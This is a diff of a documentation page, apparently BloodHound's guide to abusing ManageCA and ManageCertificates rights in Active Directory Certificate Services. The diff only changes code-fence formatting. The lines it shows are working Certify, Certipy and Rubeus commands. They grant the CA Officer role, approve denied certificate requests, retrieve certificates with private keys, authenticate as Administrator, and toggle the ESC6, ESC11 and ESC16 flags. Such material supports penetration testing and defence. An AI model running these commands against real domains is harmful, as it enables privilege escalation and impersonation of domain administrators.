@@ -32,37 +32,37 @@ Role separation (when enabled) prevents a single principal from holding both Man
 **Windows**
 
 Grant the CA Officer ([ManageCertificates](/resources/edges/manage-certificates)) role with Certify (v2.0):
-```cmd
+```cmd inline
 Certify.exe manage-ca --ca ca01.corp.local\CORP-CA01-CA --officer S-1-5-21-XXXXXXXXX-XXXXXXXXX-XXXXXXXXX-12345
 ```
 Request an ESC1 (or other high-value) certificate you don't have enrollment rights for:
-```cmd
+```cmd inline
 Certify.exe request --ca ca01.corp.local\CORP-CA01-CA --template CustomUser --upn Administrator --sid S-1-5-21-XXXXXXXXX-XXXXXXXXX-XXXXXXXXX-500
 ```
 Approve the denied certificate request by ID:
-```cmd
+```cmd inline
 Certify.exe manage-ca --ca ca01.corp.local\CORP-CA01-CA --issue-id 1337
 ```
 Download the certificate (captures private key in Base64 PFX):
-```cmd
+```cmd inline
 Certify.exe request-download --ca ca01.corp.local\CORP-CA01-CA --id 1337 --private-key <Base64PrivateKey>
 ```
 Authenticate using the certificate (example with Rubeus):
-```cmd
+```cmd inline
 Rubeus.exe asktgt /user:Administrator /certificate:<Base64PFX> /ptt
 ```
 
 **Linux**
 Grant CA Officer ([ManageCertificates](/resources/edges/manage-certificates)) role:
-```bash
+```bash inline
 certipy ca -ca 'corp-DC-CA' -add-officer john -username john@corp.local -password 'Passw0rd'
 ```
 Issue (approve) a previously denied request:
-```bash
+```bash inline
 certipy ca -ca 'corp-DC-CA' -issue-request 785 -username john@corp.local -password 'Passw0rd'
 ```
 Retrieve the certificate:
-```bash
+```bash inline
 certipy req -username john@corp.local -password 'Passw0rd' -ca corp-DC-CA -target ca.corp.local -retrieve 785
 ```
 
@@ -71,14 +71,14 @@ certipy req -username john@corp.local -password 'Passw0rd' -ca corp-DC-CA -targe
 **Windows**
 
 Publish/unpublish a template (e.g. enabling ESC1):
-```cmd
+```cmd inline
 Certify.exe manage-ca --ca ca01.corp.local\CORP-CA01-CA --template MyTemplate
 ```
 
 **Linux**
 
 Publish a template:
-```bash
+```bash inline
 certipy ca -ca 'corp-DC-CA' -enable-template TemplateCN -username john@corp.local -password 'Passw0rd'
 ```
 
@@ -90,7 +90,7 @@ See the ADCS ESC1 abuse documentation for subsequent exploitation steps: [ADCSES
 
 Grant or revoke CA enrollment rights (required for certificate issuance):
 
-```cmd
+```cmd inline
 Certify.exe manage-ca --ca ca01.corp.local\CORP-CA01-CA --enroll S-1-5-21-XXXXXXXXX-XXXXXXXXX-XXXXXXXXX-12345
 ```
 
@@ -98,7 +98,7 @@ Certify.exe manage-ca --ca ca01.corp.local\CORP-CA01-CA --enroll S-1-5-21-XXXXXX
 **Windows**
 
 Toggle the flag:
-```cmd
+```cmd inline
 Certify.exe manage-ca --ca ca01.corp.local\CORP-CA01-CA --esc6
 ```
 Restart of the CA service (requires local admin) is needed for the change to apply.
@@ -108,7 +108,7 @@ See the ADCS ESC6 abuse documentation for subsequent exploitation steps: [ADCSES
 **Windows**
 
 Toggle the flag:
-```cmd
+```cmd inline
 Certify.exe manage-ca --ca ca01.corp.local\CORP-CA01-CA --esc11-req
 ```
 Restart of the CA service required.
@@ -119,7 +119,7 @@ See [CoerceAndRelayNTLMToADCSRPC](/resources/edges/coerce-and-relay-ntlm-to-adcs
 **Windows**
 
 Set CA settings for ESC16:
-```cmd
+```cmd inline
 Certify.exe manage-ca --ca ca01.corp.local\CORP-CA01-CA --esc16
 ```
 Restart of the CA service required.
